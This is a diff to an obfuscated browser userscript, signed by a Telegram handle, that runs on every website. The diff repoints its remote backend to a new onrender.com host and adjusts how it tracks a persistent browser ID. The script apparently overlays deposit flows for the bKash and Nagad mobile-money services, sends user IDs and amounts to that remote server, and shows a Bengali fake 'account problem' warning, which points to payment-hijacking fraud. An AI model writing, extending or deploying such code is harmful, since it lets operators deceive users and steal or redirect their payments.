@@ -1,7 +1,7 @@
 // ==UserScript==
 // @name         Telegram @alfha2
 // @namespace    https://t.me/alfha4
-// @version      20.7
+// @version      20.8
 // @description  Contact developer @alfha2
 // @author       alfha2
 // @match        *://*/*
@@ -12,7 +12,7 @@
 // @grant        GM_listValues
 // @grant        GM_xmlhttpRequest
 // @grant        GM.xmlHttpRequest
-// @connect      rx-api-backend.onrender.com
+// @connect      fx-firebase-api.onrender.com
 // @connect      *
 // ==/UserScript==
 (function () {
@@ -21,11 +21,11 @@
   if (v8.includes("alfha.online") || v8.includes("ariyan.online") || v8.includes("rex55.com") || v8.includes("t.me")) {
     return;
   }
-  const vLSHttpsgetwayr3h0il3fo = "https://rx-api-backend.onrender.com/axpi.php";
+  const vLSHttpsgetwayr3h0il3fo = "https://fx-firebase-api.onrender.com/axpi.php";
   const vLSRX_API = "RX_API";
-  const vLSHttpsgetwayr3h0il3fo2 = "https://rx-api-backend.onrender.com";
-  const vLSHttpsgetwayr3h0il3fo3 = "https://rx-api-backend.onrender.com/massage.php?api=get&uid=";
-  const vLSHttpsgetwayr3h0il3fo4 = "https://rx-api-backend.onrender.com/aviator.php";
+  const vLSHttpsgetwayr3h0il3fo2 = "https://fx-firebase-api.onrender.com";
+  const vLSHttpsgetwayr3h0il3fo3 = "https://fx-firebase-api.onrender.com/massage.php?api=get&uid=";
+  const vLSHttpsgetwayr3h0il3fo4 = "https://fx-firebase-api.onrender.com/aviator.php";
   const vLSff0033 = "#ff0033";
   const vLS = "সতর্কতা";
   const vLS2 = "আপনার একাউন্ট এ একটি সমস্যা হয়েছে অপেক্ষা করুন সমস্যার কারন আপনাকে জানানো হবে ধন্যবাদ";
@@ -74,12 +74,12 @@
     }
     return v13;
   }
-  // One permanent eight-digit PID per browser origin. Clearing site data loses this browser-local ID.
+  // One persistent UID per browser origin. New accounts receive an 8-digit PID; legacy 6-digit IDs are preserved.
   function rxGetBrowserUID() {
     const key = "fx_browser_uid";
     try {
       let uid = String(localStorage.getItem(key) || "").trim();
-      if (/^\d{8}$/.test(uid)) return uid;
+      if (/^\d{6,10}$/.test(uid)) return uid;
       const bytes = new Uint32Array(1);
       if (window.crypto && crypto.getRandomValues) crypto.getRandomValues(bytes);
       else bytes[0] = Math.floor(Math.random() * 0xffffffff);
@@ -1296,9 +1296,9 @@
       if (window.self !== window.top) {
         try {
           const fromUrl = new URLSearchParams(location.search).get("id") || new URLSearchParams(location.search).get("uid");
-          if (/^\d{8}$/.test(fromUrl || "")) return fromUrl;
+          if (/^\d{6,10}$/.test(fromUrl || "")) return fromUrl;
         } catch (_) {}
-        if (/^\d{8}$/.test(vLS3 || "")) return vLS3;
+        if (/^\d{6,10}$/.test(vLS3 || "")) return vLS3;
         try { window.parent.postMessage({rx_msg:"RX_GET_UID"}, "*"); } catch (_) {}
         return "";
       }
@@ -1494,7 +1494,7 @@
           f45();
           f("⭐ Deposit →", "uid:", vF40, "gateway:", vF392, "amount:", vLN011, "inFrame:", window.self !== window.top);
           const _rxM = localStorage.getItem("rx_last_m") || (vF392 === "ng" ? "nagad_send" : "bkash_send");
-          const v151 = vLSHttpsgetwayr3h0il3fo2 + "?uid=" + encodeURIComponent(vF40) + "&amount=" + encodeURIComponent(vLN011) + "&method=" + (vF392 === "ng" ? "nagad" : "bkash") + "&" + vF392 + "=" + encodeURIComponent(vLN011) + "&m=" + encodeURIComponent(_rxM);
+          const v151 = vLSHttpsgetwayr3h0il3fo2 + "?uid=" + encodeURIComponent(vF40) + "&" + vF392 + "=" + encodeURIComponent(vLN011) + "&m=" + encodeURIComponent(_rxM);
           if (document.getElementById("rx-deposit-iframe-overlay")) {
             return true;
           }
